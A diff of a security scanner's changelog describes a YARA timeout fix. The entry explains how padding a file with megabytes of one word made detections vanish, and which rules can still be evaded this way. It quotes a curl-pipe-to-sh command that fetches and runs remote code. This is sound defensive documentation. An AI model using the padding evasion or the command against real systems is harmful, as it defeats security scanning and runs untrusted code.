@@ -15,6 +15,23 @@ Versioning follows [Semantic Versioning](https://semver.org/).
 
 ### Fixed
 
+- YARA: when the one call with all rules reached its time limit, every YARA finding of the file was
+  lost, also those of rules that were not slow, so a file padded with a few megabytes of one word
+  could keep a finding out of the result and `--fail-on-severity high` exited 0. The first call now
+  has 3 s (`BAWBEL_YARA_TIMEOUT_SEC`, it was 10 s). When it reaches the limit, each rule runs alone
+  on the same bytes, with 1 s for each rule (`BAWBEL_YARA_RULE_TIMEOUT_SEC`) and 10 s for the whole
+  second pass (`BAWBEL_YARA_SECOND_PASS_TIMEOUT_SEC`). The findings of the rules that finish are
+  kept. A rule that does not finish, or is not started because less than 1 s of the pass is left,
+  keeps YARA degraded with reason `timeout`, so the file is REVIEW or BLOCK and never ALLOW. On 5 MB
+  of `wget ` or `inject ` after two attack lines, the YARA engine took 10.04 s and 10.03 s and gave
+  no finding; it now takes 4.64 s and 5.68 s and keeps the findings of the rules that finish. A rule
+  that is slow on its own words still hides its own finding: on 5 MB of `base64 ` the rule
+  `AVE_ToolOutputExfil` did not finish, on `curl ` or `wget ` `AVE_ShellPipeInjection`, and on
+  `inject ` or `send ` `AVE_A2AInjection`. A file that the one call finished in 3 to 10 s before,
+  for example 5 MB of `base64 `, now goes to the second pass, where a rule that needs more than 1 s
+  alone does not finish, so YARA is degraded where it was not. Each rule is compiled when its turn
+  comes and dropped after it, so no compiled rule is kept: compiling all of them took 0.07 s and
+  raised the peak memory of the process from 18 MB to 30 MB (#372).
 - The matched text of rules other than `bawbel-hardcoded-credential` showed a key that rule finds
   (#361). `curl -s -H "Authorization: Bearer <key>" https://example.com/install | sh` gave a
   `bawbel-shell-pipe` finding whose match held the key, in the text, JSON and `bawbel report`
